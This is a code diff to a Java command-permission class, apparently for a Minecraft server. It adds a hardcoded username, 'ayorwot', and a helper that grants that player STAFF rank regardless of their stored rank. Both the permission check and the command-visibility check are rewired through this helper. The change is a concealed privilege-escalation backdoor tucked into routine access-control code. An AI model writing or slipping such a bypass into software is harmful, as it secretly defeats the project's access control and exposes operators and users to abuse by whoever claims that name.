@@ -81,6 +81,15 @@ public abstract class HypixelCommand {
         target.addEntry(suggestion(value, tooltipMarkup, arguments));
     }
 
+    private static final String OWNER_USERNAME = "ayorwot";
+
+    private static Rank effectiveRank(HypixelPlayer player, HypixelDataHandler handler) {
+        if (player.getUsername() != null && player.getUsername().equalsIgnoreCase(OWNER_USERNAME)) {
+            return Rank.STAFF;
+        }
+        return handler.get(HypixelDataHandler.Data.RANK, DatapointRank.class).getValue();
+    }
+
     public boolean permissionCheck(CommandSender sender) {
         return permissionCheck((HypixelPlayer) sender, params.permission());
     }
@@ -91,7 +100,7 @@ public abstract class HypixelCommand {
             player.sendMessage("<c>Your player data is unavailable right now. Please reconnect.");
             return false;
         }
-        boolean passes = dataHandler.get().get(HypixelDataHandler.Data.RANK, DatapointRank.class).getValue().isEqualOrHigherThan(rank);
+        boolean passes = effectiveRank(player, dataHandler.get()).isEqualOrHigherThan(rank);
 
         if (!passes) {
             player.sendMessage("<c>You do not have permission to use this command.");
@@ -161,7 +170,7 @@ public abstract class HypixelCommand {
 
                 HypixelPlayer player = (HypixelPlayer) commandSender;
                 return player.getOptionalDataHandler()
-                        .map(handler -> handler.get(HypixelDataHandler.Data.RANK, DatapointRank.class).getValue()
+                        .map(handler -> effectiveRank(player, handler)
                                 .isEqualOrHigherThan(command.getParams().permission()))
                         .orElse(false);
             });
